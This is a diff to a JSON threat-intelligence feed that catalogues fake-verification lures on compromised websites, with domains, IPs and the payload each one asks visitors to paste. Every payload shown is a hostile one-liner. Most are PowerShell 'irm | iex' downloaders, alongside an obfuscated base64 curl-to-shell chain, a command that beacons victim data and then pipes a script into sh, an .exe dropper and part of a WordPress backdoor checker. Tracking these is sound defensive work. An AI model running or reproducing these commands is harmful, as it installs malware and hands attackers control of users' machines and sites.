@@ -1,5 +1,113 @@
 [
   {
+    "UrlDomain": "truenorthbox.uk",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://cloflare-codes.beer/bf853bff1f998675"
+    ],
+    "IP": [
+      "160.153.0.137"
+    ],
+    "Related": [
+      {
+        "Value": "https://cloflare-codes.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29945726",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'cloflare-codes.beer/bf853bff1f998675'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloflare-codes.beer/bf853bff1f998675"
+    ],
+    "ReportId": "cmxeuu4en06ih0omlaaamp4he",
+    "ScannedAt": "2026-12-08T15:29:07.346000+00:00"
+  },
+  {
+    "UrlDomain": "tickettossersclub.ca",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://cloflare-codes.beer/66d317bee399dadd"
+    ],
+    "IP": [
+      "160.153.0.82"
+    ],
+    "Related": [],
+    "Payload": "irm 'cloflare-codes.beer/66d317bee399dadd'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloflare-codes.beer/66d317bee399dadd"
+    ],
+    "ReportId": "cmxeuqzvj06gt0omllnamkvlh",
+    "ScannedAt": "2026-12-08T15:26:41.519000+00:00"
+  },
+  {
+    "UrlDomain": "www.joelsview.com",
+    "DeliveryUrl": [
+      "cloflare-codes.beer",
+      "base.gateway.tenderly.co"
+    ],
+    "PayloadUrl": [
+      "http://timelevel12.com/big"
+    ],
+    "IP": [
+      "45.63.35.131"
+    ],
+    "Related": [
+      {
+        "Value": "https://base.gateway.tenderly.co",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://cloflare-codes.beer/api.php?s=05eba1c31d40ace2c6cfb4801839c576e960a14858198764&amp;_v=29945723",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "_35fa=21bf0be90a;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC9iZDQ0MGIxNGZmODBiY2RiOWEyNzAzNDdiNDYwNjM1MWI2MTcxNDE3NWE2NWI1MjU4ZTM5ODAxYjgxMGVkMDQyJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxeuqb4s06g80omlz7j62m7b",
+    "ScannedAt": "2026-12-08T15:26:09.438000+00:00"
+  },
+  {
+    "UrlDomain": "dowonsystems.co.kr",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://cloflare-codes.beer/c7849b8bc99aae6a"
+    ],
+    "IP": [
+      "45.55.39.119"
+    ],
+    "Related": [],
+    "Payload": "irm 'cloflare-codes.beer/c7849b8bc99aae6a'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloflare-codes.beer/c7849b8bc99aae6a"
+    ],
+    "ReportId": "cmxeupro906f30omljosgkd4q",
+    "ScannedAt": "2026-12-08T15:25:44.203000+00:00"
+  },
+  {
+    "UrlDomain": "ramadan.quranurdu.com",
+    "DeliveryUrl": [
+      "cloudflare-verlfy.com"
+    ],
+    "PayloadUrl": [
+      "https://cloudflare-verlfy.com/8pchkbdes5/467c2928024c4333"
+    ],
+    "IP": [
+      "159.69.90.79"
+    ],
+    "Related": [],
+    "Payload": "(irm 'https://cloudflare-verlfy[.]com/8pchkbdes5/467c2928024c4333')|iex",
+    "ResolvedDownloadUrl": [
+      "https://cloudflare-verlfy.com/8pchkbdes5/467c2928024c4333"
+    ],
+    "ReportId": "cmxetveab06dn0omlr4u1hs4d",
+    "ScannedAt": "2026-12-08T15:02:07.198000+00:00"
+  },
+  {
     "UrlDomain": "testchaina21.gtechweb.au",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -2489,222 +2597,5 @@
     ],
     "ReportId": "cmxdfhkjb005c0omlmfua0gf4",
     "ScannedAt": "2026-12-07T15:31:41.330000+00:00"
-  },
-  {
-    "UrlDomain": "publicfuels.com.pk",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "IP": [
-      "23.128.129.132"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "ReportId": "cmxdfgig8003z0omlsxow18r9",
-    "ScannedAt": "2026-12-07T15:30:51.943000+00:00"
-  },
-  {
-    "UrlDomain": "www.zavarovanje-osiguranje.eu",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "IP": [
-      "192.36.38.206"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "ReportId": "cmxdfg73v00350omldrujve66",
-    "ScannedAt": "2026-12-07T15:30:37.239000+00:00"
-  },
-  {
-    "UrlDomain": "jupiter.co.mz",
-    "DeliveryUrl": [
-      "likingdropout.site"
-    ],
-    "PayloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "IP": [
-      "162.241.24.98"
-    ],
-    "Related": [],
-    "Payload": "$tok='aFrGFQxGVlDz-aVh0N6vvN-SyUqwqKLhFkpjK2BUi7I';$id='ea154a19a7a4f08d';$interval=420; function _ea_inv($cfg){ $r=array('ts'=>time(),'wp'=>(function_exists('get_bloginfo')?get_bloginfo('version'):''),'php'=>PHP_VERSION); $chk=function($p,$m){$o=array('path'=>$p,'exists'=>false,'marker'=>false,'size'=>0);if(!$p||!is_string($p))return $o; if(@is_file($p)){$b=@file_get_contents($p);$o['exists']=true;$o['size']=strlen((string)$b);$o['marker']=($b&&strpos($b,$m)!==false);}return $o;}; $r['stub']=$chk($cfg['stub'],$cfg['ctrl']); $vis=array('plugin'=>null,'paths'=>array()); foreach($cfg['vis_paths'] as $_vp){$vis['paths'][]=$chk($_vp,$cfg['vis']);} $found=null;foreach($vis['paths'] as $_p){if(!empty($_p['marker'])){$found=$_p;break;}} if(!$found){$pd=WP_CONTENT_DIR.'/plugins';if(@is_dir($pd)){foreach(@glob($pd.'/*/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_plug')!==false){$found=$chk($_f,'// ea_plug');break;}}} $vis['plugin']=$found?:array('path'=>'','exists'=>false,'marker'=>false); $r['visitor']=$vis; $mu=array('path'=>'','exists'=>false,'marker'=>false);$md=WP_CONTENT_DIR.'/mu-plugins'; if(@is_dir($md)){foreach(@glob($md.'/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_mu')!==false){$mu=$chk($_f,'// ea_mu');break;}}} $r['mu_autologin']=$mu; $ft=0;$fw=0;$td=WP_CONTENT_DIR.'/themes';if(@is_dir($td)){foreach(@glob($td.'/*/functions.php')?:array() as $_f){$ft++;$b=@file_get_contents($_f);if($b&&strpos($b,'// _ea_al')!==false)$fw++;}} $r['functions_autologin']=array('themes_total'=>$ft,'themes_with_marker'=>$fw); $wpc=array('path'=>(defined('ABSPATH')?ABSPATH.'wp-config.php':''),'exists'=>false,'marker'=>false); if($wpc['path']&&@is_file($wpc['path'])){$b=@file_get_contents($wpc['path']);$wpc['exists']=true;$wpc['marker']=($b&&(",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmxdffvma001f0oml48sazam9",
-    "ScannedAt": "2026-12-07T15:30:22.275000+00:00"
-  },
-  {
-    "UrlDomain": "contaeordem.stg.azship.com.br",
-    "DeliveryUrl": [
-      "fastly.jsdelivr.net"
-    ],
-    "PayloadUrl": [
-      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa",
-      "https://fastly.jsdelivr.net/g"
-    ],
-    "IP": [
-      "157.230.233.142"
-    ],
-    "Related": [],
-    "Payload": "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX",
-    "ResolvedDownloadUrl": [
-      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa"
-    ],
-    "ReportId": "cmxdffgmq000i0omlp1sv54q7",
-    "ScannedAt": "2026-12-07T15:30:02.927000+00:00"
-  },
-  {
-    "UrlDomain": "isoxpertsso.com",
-    "DeliveryUrl": [
-      "nggyt5kp.bulanimlek.fun"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "108.167.132.97"
-    ],
-    "Related": [],
-    "Payload": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'nggyt5kp[.]bulanimlek[.]fun/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmxdf0lhy00c70omlw2i5rckh",
-    "ScannedAt": "2026-12-07T15:18:29.416000+00:00"
-  },
-  {
-    "UrlDomain": "sobitbasnet.com.np",
-    "DeliveryUrl": [
-      "browse-gh-codes.beer",
-      "script.google.com",
-      "script-six-tawny.vercel.app",
-      "2fsobitbasnet.com.np"
-    ],
-    "PayloadUrl": [
-      "https://script-six-tawny.vercel.app/lin",
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/win",
-      "https://script-six-tawny.vercel.app/mac"
-    ],
-    "IP": [
-      "188.114.96.0"
-    ],
-    "Related": [],
-    "Payload": "curl -sL -d \"id=d179e133-7556-450f-b21d-9d2e7f6a8d82&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fsobitbasnet.com.np%2F&os=Linux%20x86_64&lastVisitAt=2026-12-07T15%3A13%3A37.656Z&lastShellAt=2026-12-07T15%3A13%3A37.656Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
-    "ResolvedDownloadUrl": [
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/lin"
-    ],
-    "ReportId": "cmxdevjd800870oml4yje2nv6",
-    "ScannedAt": "2026-12-07T15:14:33.375000+00:00"
-  },
-  {
-    "UrlDomain": "elektrobikecalp.es",
-    "DeliveryUrl": [
-      "woodland-furniture.com"
-    ],
-    "PayloadUrl": [
-      "https://woodland-furniture.com"
-    ],
-    "IP": [
-      "195.78.66.109"
-    ],
-    "Related": [],
-    "Payload": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit",
-    "ResolvedDownloadUrl": [
-      "https://woodland-furniture.com"
-    ],
-    "ReportId": "cmxderbqu005n0omlg59fptiz",
-    "ScannedAt": "2026-12-07T15:11:16.869000+00:00"
-  },
-  {
-    "UrlDomain": "jobstation.ca",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "IP": [
-      "74.208.236.26"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "ReportId": "cmxdeqjm4004k0omlqvpskf8s",
-    "ScannedAt": "2026-12-07T15:10:40.400000+00:00"
-  },
-  {
-    "UrlDomain": "ajpublishing.com",
-    "DeliveryUrl": [
-      "app.clickfunnels.com"
-    ],
-    "PayloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "IP": [
-      "108.179.232.62"
-    ],
-    "Related": [
-      {
-        "Value": "https://aljennings.clickfunnels.com/launch-page-1",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://app.clickfunnels.com/cf.js",
-        "Type": "Reference"
-      },
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "ReportId": "cmxdepkj8003l0omly20noegb",
-    "ScannedAt": "2026-12-07T15:09:54.947000+00:00"
-  },
-  {
-    "UrlDomain": "bravopumps.com.au",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "IP": [
-      "78.157.216.83"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "ReportId": "cmxdenn9z000h0omlqqwybw3a",
-    "ScannedAt": "2026-12-07T15:08:25.151000+00:00"
   }
 ]
